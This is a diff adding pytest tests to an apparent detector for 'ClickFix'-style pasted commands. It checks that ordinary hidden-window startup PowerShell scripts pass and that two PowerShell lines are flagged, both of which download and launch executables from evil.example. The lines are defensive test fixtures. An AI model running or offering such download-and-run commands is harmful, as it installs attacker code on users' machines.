@@ -89,3 +89,17 @@ def test_the_stopped_command_is_shown_and_can_be_allowed(monkeypatch, tmp_path):
     out = a.act_clickfix_allow(CLICKFIX[6])
     assert out["kind"] == "ok" and clickfix.normalize(CLICKFIX[6]) in sentinel.allowed
     assert CLICKFIX[6] in a.settings.clickfix_allowed
+
+
+@pytest.mark.parametrize("text", [  # what programs run at log-in: hidden windows and their own scripts are normal
+    "powershell -NoProfile -WindowStyle Hidden -File C:\\Program Files\\Vendor\\update.ps1",
+    "powershell.exe -nop -ep bypass -c Get-Process",
+    "powershell -ExecutionPolicy Bypass -File .\\startup.ps1",
+])
+def test_start_up_scripts_are_not_stopped(text):
+    assert clickfix.assess(text) == (False, [])
+
+
+def test_hidden_download_and_run_is_stopped():
+    assert clickfix.assess("powershell -nop -w hidden -c iwr https://evil.example/x.exe -outfile $env:temp\\x.exe")[0]
+    assert clickfix.assess("powershell -w hidden -c Start-Process https://evil.example/p.exe")[0]
